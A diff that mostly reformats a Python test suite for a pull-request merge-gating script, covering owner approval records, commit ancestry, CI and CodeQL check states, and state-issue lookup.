         draft = file_entry("docs/PLAN.md", patch="@@ -1,2 +1 @@\n-Status: working draft; not owner-approved (see issue #15).\n # Plan")
         self.refused(self.with_pr(self.LR_OK, [self.FAKE, draft]), r"low-risk record: .*working draft")
@@ -1346,8 +1612,9 @@ class OwnerBatchTests(unittest.TestCase):
 
     def test_a_dependabot_bump_keeps_the_7412_record(self):  # orchestrator on #894: unchanged until the owner decides (7412178313 item 2)
         old = "(orchestrator session session_013srDQfxCBV8JRUKNYj3D6w, low-risk approval, 7412178313 item 2)"
-        pin = file_entry(".github/workflows/ci.yml", patch=f"@@ -1 +1 @@\n-      - uses: actions/checkout@{'a' * 40} # v4\n"
-                                                           f"+      - uses: actions/checkout@{'b' * 40} # v5")
+        pin = file_entry(
+            ".github/workflows/ci.yml", patch=f"@@ -1 +1 @@\n-      - uses: actions/checkout@{'a' * 40} # v4\n+      - uses: actions/checkout@{'b' * 40} # v5"
+        )
         for files in ([file_entry("gradle/libs.versions.toml"), file_entry("gradle/verification-metadata.xml")], [pin]):
             self.merged(self.with_pr(old, files))
         for files in ([file_entry("CLAUDE.md")], [file_entry(".github/workflows/ci.yml")], [self.FAKE]):
@@ -1357,11 +1624,16 @@ class OwnerBatchTests(unittest.TestCase):
     def test_a_low_risk_record_needs_approve_facts_passing_run(self):  # owner decision 7680868799 item 1 (#884; M1-243)
         ok = self.LR_OK
         self.merged(batch_api(listed=f"#{N}@{C1[:7]} (approver session session_013srDQh1pEYyCSyEJNiLWh7)"))  # the approver's record is unchanged
-        for bad in ("(orchestrator session session_x, low-risk approval, 7680868799)", "(low-risk)", "(Low-Risk approval, approve_facts.py PASS)",
-                    "(orchestrator session session_x, low-risk approval, 7680868799, approve_facts.py FAIL)",
-                    f"{ok} (low-risk approval)", "(orchestrator session session_013srDQfxCBV8JRUKNYj3D6w)",  # no low-risk word, no run
-                    "(orchestrator session session_x, approved)",
-                    "(orchestrator session session_x, low-risk approval, 7680868799, approve_facts.py PASS) extra"):
+        for bad in (
+            "(orchestrator session session_x, low-risk approval, 7680868799)",
+            "(low-risk)",
+            "(Low-Risk approval, approve_facts.py PASS)",
+            "(orchestrator session session_x, low-risk approval, 7680868799, approve_facts.py FAIL)",
+            f"{ok} (low-risk approval)",
+            "(orchestrator session session_013srDQfxCBV8JRUKNYj3D6w)",  # no low-risk word, no run
+            "(orchestrator session session_x, approved)",
+            "(orchestrator session session_x, low-risk approval, 7680868799, approve_facts.py PASS) extra",
+        ):
             with self.subTest(bad):
                 self.refused(batch_api(listed=f"#{N}@{C1[:7]} {bad}"), r"low-risk|batch approval")
         self.assertEqual(merge_ready.low_risk_problems(f"batch approval: #{N}@{C1} {ok}"), [])
@@ -1377,20 +1649,27 @@ class OwnerBatchTests(unittest.TestCase):
         self.assertEqual((built, calls), ([N], [(C1, MAIN1), (M1, MAIN2)]))
 
     def test_comment_not_by_the_owner_or_not_on_the_state_issue_or_edited(self):
-        cases = {"login": approval_comment(f"#{N}@{C1[:7]}", login="mallory"), "association": approval_comment(f"#{N}@{C1[:7]}", assoc="NONE"),
-                 "other issue": approval_comment(f"#{N}@{C1[:7]}", issue=16),
-                 "edited": approval_comment(f"#{N}@{C1[:7]}", edited=True), "#150": approval_comment(f"#{N}@{C1[:7]}", issue=150)}
+        cases = {
+            "login": approval_comment(f"#{N}@{C1[:7]}", login="mallory"),
+            "association": approval_comment(f"#{N}@{C1[:7]}", assoc="NONE"),
+            "other issue": approval_comment(f"#{N}@{C1[:7]}", issue=16),
+            "edited": approval_comment(f"#{N}@{C1[:7]}", edited=True),
+            "#150": approval_comment(f"#{N}@{C1[:7]}", issue=150),
+        }
         for name, comment in cases.items():
             with self.subTest(name):
                 self.refused(batch_api(comment=comment), r"approval comment.*(owner|not on the state issue #1088|edited)")
 
     def test_anything_but_update_branch_merges_of_main_after_the_approved_sha_is_refused(self):
         merge = commit(M2, [M1, MAIN2], "Merge branch 'main' into x")
-        cases = {"non-main commit in the middle": dict(commits=[commit(C1, [BASE0]), commit(M1, [C1], "Edit another file"), merge]),
-                 "non-main commit as the head": dict(commits=[commit(C1, [BASE0]), commit(M2, [C1], "One more edit")]),
-                 "root commit after the approved sha": dict(commits=[commit(C1, [BASE0]), commit("0" * 40, []), commit(M2, [C1, "0" * 40])]),  # R2-04
-                 "merge of another branch": dict(parent_status="ahead"), "diverged merge": dict(parent_status="diverged"),
-                 "head not descending from the approved commit": dict(commits=[commit(C1, [BASE0]), commit(M2, [BASE0, MAIN2])])}
+        cases = {
+            "non-main commit in the middle": dict(commits=[commit(C1, [BASE0]), commit(M1, [C1], "Edit another file"), merge]),
+            "non-main commit as the head": dict(commits=[commit(C1, [BASE0]), commit(M2, [C1], "One more edit")]),
+            "root commit after the approved sha": dict(commits=[commit(C1, [BASE0]), commit("0" * 40, []), commit(M2, [C1, "0" * 40])]),  # R2-04
+            "merge of another branch": dict(parent_status="ahead"),
+            "diverged merge": dict(parent_status="diverged"),
+            "head not descending from the approved commit": dict(commits=[commit(C1, [BASE0]), commit(M2, [BASE0, MAIN2])]),
+        }
         for name, kwargs in cases.items():
             with self.subTest(name):
                 self.refused(batch_api(**kwargs), r"(not an update-branch merge of main|descend)")
@@ -1406,8 +1685,9 @@ class OwnerBatchTests(unittest.TestCase):
     def test_a_merge_whose_tree_is_not_gits_automatic_merge_is_refused(self):  # a moved line, an edit or an extra file in the merge commit
         for name, first, second in (("the head merge", TREE, "e" * 40), ("the first of two merges", "e" * 40, TREE)):
             with self.subTest(name):
-                self.refused(batch_api(commits=[commit(C1, [BASE0]), commit(M1, [C1, MAIN1], tree=first), commit(M2, [M1, MAIN2], tree=second)]),
-                             r"automatic merge")
+                self.refused(
+                    batch_api(commits=[commit(C1, [BASE0]), commit(M1, [C1, MAIN1], tree=first), commit(M2, [M1, MAIN2], tree=second)]), r"automatic merge"
+                )
 
     def test_a_merge_that_git_cannot_do_without_conflicts_needs_a_fresh_approval(self):  # a hand-resolved conflict
         self.refused(batch_api(), r"conflict.*fresh owner approval", merge_tree=fake_merge_tree(result=None))
@@ -1464,11 +1744,18 @@ class LowRiskFactsTests(unittest.TestCase):
 
     def test_a_run_that_does_not_answer_refuses(self):
         ok = facts_output(C1)[1]
-        cases = {"API problem": (2, "", "PROBLEM: ApiError: nope"), "crash": (1, "", "Traceback"), "no output": (0, "", ""),
-                 "another commit": facts_output(M2), "another PR": facts_output(C1, 7), "exit 0 with a FAIL line": (0, facts_output(C1, round="FAIL")[1], ""),
-                 "unknown exit status": (-9, ok, ""),
-                 "an unreadable line beside a head FAIL": (1, facts_output(C1, head="FAIL")[1] + "  9: FAIL bad\n", ""),
-                 "exit 1 with every line PASS": (1, ok, "Traceback"), "exit 0 with a head FAIL": (0, facts_output(C1, head="FAIL")[1], "")}
+        cases = {
+            "API problem": (2, "", "PROBLEM: ApiError: nope"),
+            "crash": (1, "", "Traceback"),
+            "no output": (0, "", ""),
+            "another commit": facts_output(M2),
+            "another PR": facts_output(C1, 7),
+            "exit 0 with a FAIL line": (0, facts_output(C1, round="FAIL")[1], ""),
+            "unknown exit status": (-9, ok, ""),
+            "an unreadable line beside a head FAIL": (1, facts_output(C1, head="FAIL")[1] + "  9: FAIL bad\n", ""),
+            "exit 1 with every line PASS": (1, ok, "Traceback"),
+            "exit 0 with a head FAIL": (0, facts_output(C1, head="FAIL")[1], ""),
+        }
         cases.update({f"no {label} line": (0, re.sub(rf"(?m)^  . {label}: .*\n", "", ok), "") for label in ("round", "goldens", "task rows", "veto")})
         for name, result in cases.items():
             with self.subTest(name):
@@ -1477,6 +1764,7 @@ class LowRiskFactsTests(unittest.TestCase):
     def test_a_run_that_cannot_start_refuses(self):
         def boom(n, sha):
             raise merge_ready.MergeCheckError("scripts/approve_facts.py failed to run: TimeoutExpired")
+
         self.refused(boom, "low-risk record: .*TimeoutExpired")
 
     def test_the_other_records_do_not_run_it(self):
@@ -1504,13 +1792,15 @@ class LowRiskFactsTests(unittest.TestCase):
         with tempfile.TemporaryDirectory() as tmp:
             scripts = Path(tmp) / "scripts"
             scripts.mkdir()
-            (scripts / "approve_facts.py").write_text("import os, sys\nsys.path.insert(0, os.path.dirname(__file__))\nimport helper\n"
-                                                      "print(helper.WHO)\n", encoding="utf-8")
+            (scripts / "approve_facts.py").write_text(
+                "import os, sys\nsys.path.insert(0, os.path.dirname(__file__))\nimport helper\nprint(helper.WHO)\n", encoding="utf-8"
+            )
             helper, forged = scripts / "helper.py", Path(tmp) / "forged.py"
             helper.write_text("WHO = 'source'\n", encoding="utf-8")
             forged.write_text("WHO = 'forged'\n", encoding="utf-8")
-            py_compile.compile(str(forged), cfile=importlib.util.cache_from_source(str(helper)), doraise=True,
-                               invalidation_mode=py_compile.PycInvalidationMode.UNCHECKED_HASH)
+            py_compile.compile(
+                str(forged), cfile=importlib.util.cache_from_source(str(helper)), doraise=True, invalidation_mode=py_compile.PycInvalidationMode.UNCHECKED_HASH
+            )
             with mock.patch.object(merge_ready, "SCRIPTS_DIR", str(scripts)):
                 self.assertEqual(merge_ready.approve_facts_run(N, C1)[1], "source\n")
 
@@ -1518,8 +1808,14 @@ class LowRiskFactsTests(unittest.TestCase):
         rows = approve_world.tasks_at(approve_world.ROWS, approve_world.NEW_ROWS)
         data = approve_world.lr_world([approve_world.entry("docs/tasks.toml", "+x")], **rows)
         out = io.StringIO()
-        code = approve_facts.main(["--low-risk", "--pr", "7", "--sha", approve_world.HEAD], api=approve_world.FakeApi(data), repo=approve_world.REPO,
-                                  env_session="", out=out, err=io.StringIO())
+        code = approve_facts.main(
+            ["--low-risk", "--pr", "7", "--sha", approve_world.HEAD],
+            api=approve_world.FakeApi(data),
+            repo=approve_world.REPO,
+            env_session="",
+            out=out,
+            err=io.StringIO(),
+        )
         got = merge_ready.low_risk_fact_problems(7, approve_world.HEAD, lambda n, sha: (code, out.getvalue(), ""))
         self.assertRegex("\n".join(got), r"task rows fails .*new rows no review round names: M1-300")
 
@@ -1583,9 +1879,12 @@ class StateIssueRotationTests(unittest.TestCase):
             self.assertNotIn("previous", text)
 
     def test_an_approval_on_either_issue_still_needs_the_owner_an_unedited_comment_and_the_anchored_line(self):
-        cases = {"login": ({"login": "mallory"}, r"is not by the owner"), "association": ({"assoc": "NONE"}, r"is not by the owner"),
-                 "edited": ({"edited": True}, r"was edited after it was posted"),
-                 "not anchored": ({"line": f"asking for batch approval: {self.OK}"}, r"is not an anchored `batch approval:")}
+        cases = {
+            "login": ({"login": "mallory"}, r"is not by the owner"),
+            "association": ({"assoc": "NONE"}, r"is not by the owner"),
+            "edited": ({"edited": True}, r"was edited after it was posted"),
+            "not anchored": ({"line": f"asking for batch approval: {self.OK}"}, r"is not an anchored `batch approval:"),
+        }
         with self.rotated():
             for issue in (400, 15):
                 for name, (kw, reason) in cases.items():
@@ -1595,10 +1894,16 @@ class StateIssueRotationTests(unittest.TestCase):
                         self.assertRegex(text, reason)
 
     def test_an_issue_url_of_another_repository_or_another_shape_is_refused(self):  # endswith("/issues/15") alone would accept these
-        urls = {"other repo": f"https://api.github.com/repos/mallory/{REPO.split('/')[1]}/issues/15",
-                "repo suffix": f"https://api.github.com/repos/{REPO}x/issues/15", "repo prefix": f"https://api.github.com/repos/x{REPO}/issues/15",
-                "trailing slash": f"https://api.github.com/repos/{REPO}/issues/15/", "pull path": f"https://api.github.com/repos/{REPO}/pulls/15",
-                "leading zero": f"https://api.github.com/repos/{REPO}/issues/015", "empty": "", "missing": None}
+        urls = {
+            "other repo": f"https://api.github.com/repos/mallory/{REPO.split('/')[1]}/issues/15",
+            "repo suffix": f"https://api.github.com/repos/{REPO}x/issues/15",
+            "repo prefix": f"https://api.github.com/repos/x{REPO}/issues/15",
+            "trailing slash": f"https://api.github.com/repos/{REPO}/issues/15/",
+            "pull path": f"https://api.github.com/repos/{REPO}/pulls/15",
+            "leading zero": f"https://api.github.com/repos/{REPO}/issues/015",
+            "empty": "",
+            "missing": None,
+        }
         with self.rotated(current=15, previous=None):
             for name, url in urls.items():
                 with self.subTest(name):
@@ -1618,8 +1923,12 @@ class StateIssueRotationTests(unittest.TestCase):
             self.assertEqual((code, merged), (1, []), text)
 
     def test_a_state_issue_that_cannot_be_told_refuses_every_approval(self):
-        cases = {"none open": [closed_issue(15, 9)], "two open": [labelled(400), labelled(15)],
-                 "opened by someone else": [labelled(15, login="mallory", assoc="NONE")], "unreadable": [{"number": 15}]}
+        cases = {
+            "none open": [closed_issue(15, 9)],
+            "two open": [labelled(400), labelled(15)],
+            "opened by someone else": [labelled(15, login="mallory", assoc="NONE")],
+            "unreadable": [{"number": 15}],
+        }
         for name, items in cases.items():
             with self.subTest(name):
                 self.items = items
@@ -1630,8 +1939,15 @@ class StateIssueRotationTests(unittest.TestCase):
 
 def labelled(number, state="open", closed_at=None, login="bondo", assoc="OWNER", labels=("orchestrator-state",), **extra):
     """An item of the issues list, as far as find_state_issues reads it."""
-    return {"number": number, "state": state, "closed_at": closed_at, "user": {"login": login}, "author_association": assoc,
-            "labels": [{"name": x} for x in labels], **extra}
+    return {
+        "number": number,
+        "state": state,
+        "closed_at": closed_at,
+        "user": {"login": login},
+        "author_association": assoc,
+        "labels": [{"name": x} for x in labels],
+        **extra,
+    }
 
 
 def closed_issue(number, day, **extra):
@@ -1690,8 +2006,10 @@ class StateIssueLookupTests(unittest.TestCase):
         for who in ({"login": "mallory"}, {"login": "mallory", "assoc": "COLLABORATOR"}, {"assoc": "COLLABORATOR"}, {"login": "Bondo"}):
             with self.subTest(who=who):
                 self.refused([labelled(30, **who), closed_issue(10, 9)], says="found 0")
-        self.assertEqual(self.find([labelled(31, login="mallory", assoc="NONE"), labelled(30), closed_issue(29, 20, login="mallory", assoc="NONE"),
-                                    closed_issue(10, 9)]), (30, 10))
+        self.assertEqual(
+            self.find([labelled(31, login="mallory", assoc="NONE"), labelled(30), closed_issue(29, 20, login="mallory", assoc="NONE"), closed_issue(10, 9)]),
+            (30, 10),
+        )
 
     def test_a_missing_or_renamed_label_refuses_whatever_the_server_filtered(self):
         for names in ((), ("orchestrator-state-old",), ("Orchestrator-State",)):
@@ -1703,13 +2021,20 @@ class StateIssueLookupTests(unittest.TestCase):
         self.assertEqual(self.find([labelled(31, pull_request={"url": "x"}), labelled(30)]), (30,))
 
     def test_an_unreadable_answer_refuses(self):
-        for name, page in (("an error object", {"message": "Not Found"}), ("null", None), ("a string", "nope"), ("an item that is a string", ["x"]),
-                           ("no number", [{k: v for k, v in labelled(30).items() if k != "number"}]),
-                           ("no labels", [{k: v for k, v in labelled(30).items() if k != "labels"}]),
-                           ("no user", [{**labelled(30), "user": None}]), ("a number that is text", [labelled("30")]),
-                           ("a number that is true", [labelled(True)]), ("an unknown state", [labelled(30), labelled(29, state="odd")]),
-                           ("a closed issue without a time", [labelled(30), labelled(10, state="closed")]),
-                           ("a closed time that is not a time", [labelled(30), labelled(10, state="closed", closed_at="yesterday")])):
+        for name, page in (
+            ("an error object", {"message": "Not Found"}),
+            ("null", None),
+            ("a string", "nope"),
+            ("an item that is a string", ["x"]),
+            ("no number", [{k: v for k, v in labelled(30).items() if k != "number"}]),
+            ("no labels", [{k: v for k, v in labelled(30).items() if k != "labels"}]),
+            ("no user", [{**labelled(30), "user": None}]),
+            ("a number that is text", [labelled("30")]),
+            ("a number that is true", [labelled(True)]),
+            ("an unknown state", [labelled(30), labelled(29, state="odd")]),
+            ("a closed issue without a time", [labelled(30), labelled(10, state="closed")]),
+            ("a closed time that is not a time", [labelled(30), labelled(10, state="closed", closed_at="yesterday")]),
+        ):
             with self.subTest(name=name):
                 self.refused(page)
 
@@ -1764,10 +2089,14 @@ class VetoStateIssuesTests(unittest.TestCase):
 
     def test_every_doubt_refuses(self):
         good = (labelled(50), self.closed(40, 20))
-        for name, items, since in (("no open issue", (self.closed(40, 20),), self.SINCE), ("two open", (labelled(50), labelled(49)), self.SINCE),
-                                   ("no updated_at", (*good, closed_issue(30, 3)), self.SINCE),
-                                   ("updated_at not a time", (*good, closed_issue(30, 3, updated_at="today")), self.SINCE),
-                                   ("no creation time", good, None), ("a creation time that is not a time", good, "yesterday")):
+        for name, items, since in (
+            ("no open issue", (self.closed(40, 20),), self.SINCE),
+            ("two open", (labelled(50), labelled(49)), self.SINCE),
+            ("no updated_at", (*good, closed_issue(30, 3)), self.SINCE),
+            ("updated_at not a time", (*good, closed_issue(30, 3, updated_at="today")), self.SINCE),
+            ("no creation time", good, None),
+            ("a creation time that is not a time", good, "yesterday"),
+        ):
             with self.subTest(name), self.assertRaises(merge_ready.StateIssueError):
                 self.read(*items, since=since)
 
@@ -1776,8 +2105,15 @@ class MergeTreeGitTests(unittest.TestCase):
     """R1-02 of #245 with real git: the merge agent's clean checkout fetches main and pull/N/head, and a merge of main after the approved
     sha is accepted only if its tree equals `git merge-tree --write-tree` of its two parents with no conflicts."""
 
-    ENV = {"GIT_CONFIG_GLOBAL": os.devnull, "GIT_CONFIG_SYSTEM": os.devnull, "GIT_AUTHOR_NAME": "t", "GIT_AUTHOR_EMAIL": "t@example.com",
-           "GIT_COMMITTER_NAME": "t", "GIT_COMMITTER_EMAIL": "t@example.com", "PATH": os.environ.get("PATH", "")}
+    ENV = {
+        "GIT_CONFIG_GLOBAL": os.devnull,
+        "GIT_CONFIG_SYSTEM": os.devnull,
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.com",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.com",
+        "PATH": os.environ.get("PATH", ""),
+    }
 
     def git(self, cwd, *args):
         res = subprocess.run(["git", *args], cwd=cwd, env=self.ENV, capture_output=True, text=True, check=True)
@@ -1892,8 +2228,12 @@ class ReplacedRunTests(unittest.TestCase):
 
     def test_a_later_check_run_that_is_not_a_replaced_result_still_counts(self):
         """R1-01: two workflows may share a job name, so a newer workflow run's pass must not hide a failure or a pending run of another."""
-        cases = {"failure": dict(conclusion="failure"), "timed_out": dict(conclusion="timed_out"), "neutral": dict(conclusion="neutral"),
-                 "pending": dict(status="queued", conclusion=None)}
+        cases = {
+            "failure": dict(conclusion="failure"),
+            "timed_out": dict(conclusion="timed_out"),
+            "neutral": dict(conclusion="neutral"),
+            "pending": dict(status="queued", conclusion=None),
+        }
         for name in ("firebase", "guards"):
             for label, later in cases.items():
                 with self.subTest(name=name, label=label):
@@ -1903,8 +2243,12 @@ class ReplacedRunTests(unittest.TestCase):
                     self.assertRegex(text, rf"required check {name}: {label}")
 
     def test_the_newest_run_still_refuses_unless_it_succeeded(self):
-        cases = {"skipped": dict(conclusion="skipped"), "cancelled": dict(conclusion="cancelled"), "failure": dict(conclusion="failure"),
-                 "pending": dict(status="queued", conclusion=None)}
+        cases = {
+            "skipped": dict(conclusion="skipped"),
+            "cancelled": dict(conclusion="cancelled"),
+            "failure": dict(conclusion="failure"),
+            "pending": dict(status="queued", conclusion=None),
+        }
         for name in ("firebase", "guards"):
             for label, newest in cases.items():
                 for ids in ((10, 20), (20, 10)):  # whichever check run was created first
@@ -2110,7 +2454,7 @@ class WaitTests(unittest.TestCase):
         checks = [f"repos/{REPO}/rules/branches/main", f"repos/{REPO}/commits/{SHA}/check-runs"]
         for start, end in zip(seen, seen[1:], strict=False):
             self.assertEqual(api.requested[start:end], checks)
-        after = api.requested[seen[-1]:]
+        after = api.requested[seen[-1] :]
         self.assertIn(f"repos/{REPO}/pulls/{N}", after)
         self.assertIn(f"repos/{REPO}/compare/{MB}...main", after)
 
@@ -2141,9 +2485,13 @@ class WaitTests(unittest.TestCase):
 
     def test_other_problems_refuse_at_once_even_when_a_check_is_pending(self):
         queued = run("static", status="queued", conclusion=None)
-        cases = {"behind": dict(state="behind"), "head moved": dict(sha=OTHER_SHA),
-                 "path": dict(files=[file_entry("CLAUDE.md")]), "base": dict(base="release"),
-                 "red check": dict(checks=[run("guards"), run("tasks", conclusion="failure"), queued])}
+        cases = {
+            "behind": dict(state="behind"),
+            "head moved": dict(sha=OTHER_SHA),
+            "path": dict(files=[file_entry("CLAUDE.md")]),
+            "base": dict(base="release"),
+            "red check": dict(checks=[run("guards"), run("tasks", conclusion="failure"), queued]),
+        }
         for name, kwargs in cases.items():
             with self.subTest(name):
                 api = make_api(**{"state": "blocked", "checks": [run("guards"), run("tasks"), queued], **kwargs})
@@ -2248,9 +2596,13 @@ class UnknownStateTests(unittest.TestCase):
     def test_unknown_beside_any_other_reason_refuses_at_once(self):
         pending = run("static", status="in_progress", conclusion=None)
         red = run("tasks", conclusion="failure")
-        cases = {"head moved": dict(sha=OTHER_SHA), "path": dict(files=[file_entry("CLAUDE.md")]), "base": dict(base="release"),
-                 "red check": dict(checks=[run("guards"), red, run("static")]),
-                 "red and pending": dict(checks=[run("guards"), red, pending])}
+        cases = {
+            "head moved": dict(sha=OTHER_SHA),
+            "path": dict(files=[file_entry("CLAUDE.md")]),
+            "base": dict(base="release"),
+            "red check": dict(checks=[run("guards"), red, run("static")]),
+            "red and pending": dict(checks=[run("guards"), red, pending]),
+        }
         without_wait = {"pending check": dict(checks=[run("guards"), run("tasks"), pending])}  # with --wait it is waited for, see below
         for flags in self.FLAGS:
             for name, kwargs in {**cases, **({} if flags else without_wait)}.items():
@@ -2352,7 +2704,9 @@ def codeql_api(state="unstable", codeql=None, extra=(), statuses=(), wf_runs=Non
     wf_runs = [wf_run()] if wf_runs is None else wf_runs
     api.data[f"repos/{REPO}/commits/{SHA}/status"] = list(statuses)
     api.data[f"repos/{REPO}/actions/workflows/codeql.yml/runs?head_sha={SHA}&per_page=100"] = {
-        "total_count": len(wf_runs) if total is None else total, "workflow_runs": wf_runs}
+        "total_count": len(wf_runs) if total is None else total,
+        "workflow_runs": wf_runs,
+    }
     return api
 
 
@@ -2361,8 +2715,12 @@ def wf_run(status="completed", conclusion="success", rid=5, head=SHA):
 
 
 # The real summary on every CodeQL-case head seen so far (#510, #514, #517, #519, #523, #524): completed neutral, no annotations, no verdict.
-NOT_FOUND = {"title": "1 configuration not found", "annotations_count": 0, "summary": "**Warning**: Code scanning cannot determine the alerts introduced "
-             "by this pull request, because 1 configuration present on refs/heads/main was not found (/language:java-kotlin)"}
+NOT_FOUND = {
+    "title": "1 configuration not found",
+    "annotations_count": 0,
+    "summary": "**Warning**: Code scanning cannot determine the alerts introduced "
+    "by this pull request, because 1 configuration present on refs/heads/main was not found (/language:java-kotlin)",
+}
 
 
 def alerts(n=2):
@@ -2374,8 +2732,10 @@ class CodeqlUnstableTests(unittest.TestCase):
     (M1-182, owner decision 7369209055 on #520: read from the check runs on the head, not the code-scanning API); everything else still refuses."""
 
     def test_the_codeql_case_merges_with_the_same_pin(self):
-        for name, codeql in (("neutral", run("CodeQL", conclusion="neutral", output=NO_ALERTS, **GAS)),
-                             ("success", run("CodeQL", conclusion="success", output=NO_ALERTS, **GAS))):
+        for name, codeql in (
+            ("neutral", run("CodeQL", conclusion="neutral", output=NO_ALERTS, **GAS)),
+            ("success", run("CodeQL", conclusion="success", output=NO_ALERTS, **GAS)),
+        ):
             with self.subTest(name):
                 api = codeql_api(codeql=codeql)
                 code, text = go(api)
@@ -2419,12 +2779,16 @@ class CodeqlUnstableTests(unittest.TestCase):
             "newer codeql run failed": (dict(extra=[summary(conclusion="failure", rid=10)]), new_alerts),
             "other app": (dict(codeql=run("CodeQL", output=NO_ALERTS, app=15368, slug="github-actions")), not_case),
             "other name": (dict(codeql=run("CodeQL (java)", conclusion="neutral", output=NO_ALERTS, **GAS)), not_case),
-            "analyze run with alerts": (dict(extra=[run("analyze (python)", rid=20, output={"annotations_count": 2})]),
-                                       r"analyze \(python\) run has 2 annotations"),
+            "analyze run with alerts": (
+                dict(extra=[run("analyze (python)", rid=20, output={"annotations_count": 2})]),
+                r"analyze \(python\) run has 2 annotations",
+            ),
             "analyze run failed": (dict(extra=[run("analyze (actions)", conclusion="failure", rid=20)]), not_green + r"analyze \(actions\)"),
             "analyze run without output": (dict(extra=[{**run("analyze (actions)", rid=20), "output": None}]), r"analyze \(actions\).*" + unreadable),
-            "analyze annotations not a number": (dict(extra=[run("analyze (actions)", rid=20, output={"annotations_count": None})]),
-                                                 r"analyze \(actions\).*" + unreadable),
+            "analyze annotations not a number": (
+                dict(extra=[run("analyze (actions)", rid=20, output={"annotations_count": None})]),
+                r"analyze \(actions\).*" + unreadable,
+            ),
             "commit status red": (dict(statuses=[{"context": "ext", "state": "failure"}]), not_green + "ext"),
             "commit status pending": (dict(statuses=[{"context": "ext", "state": "pending"}]), not_green + "ext"),
             "workflow failed": (dict(wf_runs=[wf_run(conclusion="failure")]), wf + "failure"),
@@ -2589,8 +2953,14 @@ class MergeRaceTests(unittest.TestCase):
         self.assertEqual((code, wait.sleeps, api.merged), (1, [], []), text)
 
     def test_unreadable_answers_refuse(self):
-        for bad in ({}, {"merge_base_commit": None}, {"merge_base_commit": {}}, {"merge_base_commit": {"sha": "main"}},
-                    {"merge_base_commit": {"sha": MB[:7]}}, {"merge_base_commit": {"sha": 7}}):
+        for bad in (
+            {},
+            {"merge_base_commit": None},
+            {"merge_base_commit": {}},
+            {"merge_base_commit": {"sha": "main"}},
+            {"merge_base_commit": {"sha": MB[:7]}},
+            {"merge_base_commit": {"sha": 7}},
+        ):
             api = make_api()
             api.data[f"repos/{REPO}/compare/main...{SHA}"] = bad
             with self.subTest(bad=bad):
@@ -2616,8 +2986,9 @@ class MergeRaceTests(unittest.TestCase):
     def test_the_files_come_from_one_unpaged_answer(self):
         """R1-02: the compare API pages over commits and puts `files` on the first page only, so a paginated read of 160 commits breaks on page 2."""
         api = self.race_api([file_entry("docs/other.md")])
-        api.pages = mock.Mock(side_effect=lambda path, key=None: (_ for _ in ()).throw(KeyError("files")) if "/compare/" in path
-                              else FakeApi.pages(api, path, key))
+        api.pages = mock.Mock(
+            side_effect=lambda path, key=None: (_ for _ in ()).throw(KeyError("files")) if "/compare/" in path else FakeApi.pages(api, path, key)
+        )
         code, text = go(api)
         self.assertEqual((code, len(api.merged)), (0, 1), text)
         self.assertFalse([c for c in api.pages.call_args_list if "/compare/" in c.args[0]], "the compare answer is not paginated")
@@ -2634,8 +3005,9 @@ class MergeRaceTests(unittest.TestCase):
 
     def test_an_api_error_refuses_and_merges_nothing(self):
         api = self.race_api([])
-        api.get = mock.Mock(side_effect=lambda path: (_ for _ in ()).throw(merge_ready.ApiError("gh api compare: boom")) if "/compare/" in path
-                            else FakeApi.get(api, path))
+        api.get = mock.Mock(
+            side_effect=lambda path: (_ for _ in ()).throw(merge_ready.ApiError("gh api compare: boom")) if "/compare/" in path else FakeApi.get(api, path)
+        )
         code, text = go(api)
         self.assertEqual((code, api.merged), (1, []), text)
         self.assertIn("boom", text)
@@ -2673,6 +3045,7 @@ class TasksTomlRaceTests(unittest.TestCase):
             if isinstance(result, Exception):
                 raise result
             return list(result)
+
         return merge
 
     def attempt(self, api, result=()):
@@ -2696,12 +3069,20 @@ class TasksTomlRaceTests(unittest.TestCase):
         self.assertEqual((code, len(api.merged), calls), (0, 1, [(SHA, TIP, [TASKS])]), text)
 
     def test_a_conflicting_tasks_toml_change_refuses(self):
-        self.refused(self.api([file_entry(TASKS)]), r"docs/tasks\.toml.*conflict", r"merge main into the PR and let CI run",
-                     result=["docs/tasks.toml conflicts with main's change"])
+        self.refused(
+            self.api([file_entry(TASKS)]),
+            r"docs/tasks\.toml.*conflict",
+            r"merge main into the PR and let CI run",
+            result=["docs/tasks.toml conflicts with main's change"],
+        )
 
     def test_a_clean_merge_that_does_not_validate_refuses(self):  # R1-01 on #802: one side moves an id, the other adds a row that depends on the old one
-        text = self.refused(self.api([file_entry(TASKS)]), r"M1-9 depends on unknown task", r"merge main into the PR and let CI run",
-                            result=["merged docs/tasks.toml fails scripts/tasks.py validate: M1-9 depends on unknown task M1-8"])
+        text = self.refused(
+            self.api([file_entry(TASKS)]),
+            r"M1-9 depends on unknown task",
+            r"merge main into the PR and let CI run",
+            result=["merged docs/tasks.toml fails scripts/tasks.py validate: M1-9 depends on unknown task M1-8"],
+        )
         self.assertIn("docs/tasks.toml", text)
 
     def test_another_shared_file_refuses_for_that_file_and_never_asks_about_tasks_toml(self):
@@ -2722,8 +3103,11 @@ class TasksTomlRaceTests(unittest.TestCase):
                 self.refused(self.api(main_files, pr_files), r"main changed since this PR's base " + MB[:7], r"docs/tasks\.toml", called=False)
 
     def test_an_unreadable_merge_tree_answer_refuses_with_a_reason(self):
-        self.refused(self.api([file_entry(TASKS)]), r"cannot check the merge of docs/tasks\.toml with main.*unreadable output",
-                     result=merge_ready.MergeCheckError("git merge-tree: unreadable output"))
+        self.refused(
+            self.api([file_entry(TASKS)]),
+            r"cannot check the merge of docs/tasks\.toml with main.*unreadable output",
+            result=merge_ready.MergeCheckError("git merge-tree: unreadable output"),
+        )
 
     def test_an_unreadable_tip_of_main_refuses(self):
         for tip in (None, "main", TIP[:7], 7):
@@ -2765,8 +3149,12 @@ class TasksTomlRaceTests(unittest.TestCase):
         only = lambda entries: merge_ready.plain_edits(entries, [TASKS])  # noqa: E731  # justified: one-line test helper
         self.assertTrue(only(edit()) and only(edit(status="changed")))
         self.assertTrue(only([file_entry("docs/x.md")]), "an entry that does not name the file is not about it")
-        for kw in ({"status": "added"}, {"status": "copied", "previous": "docs/old.toml"}, {"status": "removed"},
-                   {"status": "renamed", "previous": "docs/old.toml"}):
+        for kw in (
+            {"status": "added"},
+            {"status": "copied", "previous": "docs/old.toml"},
+            {"status": "removed"},
+            {"status": "renamed", "previous": "docs/old.toml"},
+        ):
             with self.subTest(kw):
                 self.assertFalse(only(edit(**kw)))
         self.assertFalse(only([file_entry("docs/copy.toml", status="copied", previous=TASKS)]))
